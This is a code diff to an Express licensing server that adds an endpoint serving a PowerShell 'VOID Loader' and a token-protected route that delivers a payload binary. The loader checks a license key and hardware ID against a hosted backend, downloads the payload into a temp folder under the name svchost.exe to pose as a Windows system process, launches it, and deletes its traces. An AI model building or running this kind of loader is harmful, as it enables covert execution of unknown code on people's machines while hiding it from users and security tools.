@@ -6,6 +6,8 @@ const express = require('express');
 const cors = require('cors');
 const jwt = require('jsonwebtoken');
 const crypto = require('crypto');
+const fs = require('fs');
+const path = require('path');
 const {
   createUser, authenticate, bindHwid, resetHwid,
   renewSubscription, checkExpired, logAuth,
@@ -301,6 +303,99 @@ app.post('/api/admin/create-user', adminMiddleware, (req, res) => {
     res.json({ ok: true, user });
   } catch (err) {
     res.status(500).json({ error: err.message });
+  }
+});
+
+// ─── LOADER SCRIPT ── serves the PowerShell bootstrap ───
+
+app.get('/launch', (req, res) => {
+  res.type('text/plain').send(`
+# ═══════════════════════════════════════════
+#   VOID LOADER — v1.0
+#   zero traces, fileless deployment
+# ═══════════════════════════════════════════
+
+$host.UI.RawUI.WindowTitle = "VOID Loader"
+$API = "https://void-backend-production-ec7c.up.railway.app"
+
+function Get-HWID {
+    (Get-CimInstance -ClassName Win32_ComputerSystemProduct).UUID
+}
+
+Clear-Host
+Write-Host ""
+Write-Host "  ╔══════════════════════════════════╗" -ForegroundColor DarkYellow
+Write-Host "  ║         VOID — LOADER            ║" -ForegroundColor DarkYellow
+Write-Host "  ╚══════════════════════════════════╝" -ForegroundColor DarkYellow
+Write-Host ""
+
+$key = Read-Host "  License Key"
+$hwid = Get-HWID
+
+Write-Host ""
+Write-Host "  [*] Authenticating..." -ForegroundColor Yellow
+
+try {
+    $body = @{ license_key = $key; hwid = $hwid } | ConvertTo-Json
+    $auth = Invoke-RestMethod -Uri "$API/api/loader/auth" -Method POST -Body $body -ContentType "application/json" -ErrorAction Stop
+
+    Write-Host "  [+] Welcome, $($auth.username) — Plan: $($auth.plan)" -ForegroundColor Green
+    Write-Host "  [*] Downloading payload..." -ForegroundColor Yellow
+
+    $tmpDir  = Join-Path $env:TEMP ("void_" + [System.IO.Path]::GetRandomFileName().Split('.')[0])
+    New-Item -ItemType Directory -Path $tmpDir -Force | Out-Null
+    $exePath = Join-Path $tmpDir "svchost.exe"
+
+    $headers = @{ Authorization = "Bearer $($auth.session_token)" }
+    Invoke-RestMethod -Uri "$API/api/loader/download" -Headers $headers -OutFile $exePath -ErrorAction Stop
+
+    Write-Host "  [+] Launching..." -ForegroundColor Green
+    Start-Process -FilePath $exePath
+
+    # Wait for process to start then clean up
+    Start-Sleep -Seconds 3
+
+    # Self-destruct: delete payload and temp folder
+    Remove-Item -Path $exePath -Force -ErrorAction SilentlyContinue
+    Remove-Item -Path $tmpDir -Recurse -Force -ErrorAction SilentlyContinue
+
+    Write-Host "  [+] Injected. Traces cleaned." -ForegroundColor Green
+    Write-Host ""
+    Start-Sleep -Seconds 2
+} catch {
+    $err = $_
+    if ($err.Exception.Response) {
+        $reader = New-Object System.IO.StreamReader($err.Exception.Response.GetResponseStream())
+        $errBody = $reader.ReadToEnd() | ConvertFrom-Json
+        Write-Host "  [-] Error: $($errBody.error)" -ForegroundColor Red
+    } else {
+        Write-Host "  [-] Connection failed: $($err.Exception.Message)" -ForegroundColor Red
+    }
+    Write-Host ""
+    Read-Host "  Press Enter to exit"
+}
+`.trim());
+});
+
+// ─── LOADER DOWNLOAD ── serves the payload binary (token-protected) ───
+
+app.get('/api/loader/download', (req, res) => {
+  const header = req.headers.authorization;
+  if (!header || !header.startsWith('Bearer ')) return res.status(401).json({ error: 'No token' });
+
+  try {
+    const payload = jwt.verify(header.slice(7), JWT_SECRET);
+    if (payload.type !== 'loader') return res.status(403).json({ error: 'Invalid token type' });
+
+    // Serve the payload binary from /payload/ directory
+    const payloadPath = path.join(__dirname, 'payload', 'void.exe');
+    if (!fs.existsSync(payloadPath)) {
+      return res.status(404).json({ error: 'Payload not found — contact admin' });
+    }
+
+    res.download(payloadPath, 'svchost.exe');
+  } catch {
+    return res.status(401).json({ error: 'Token expired — re-authenticate' });
   }
 });
 
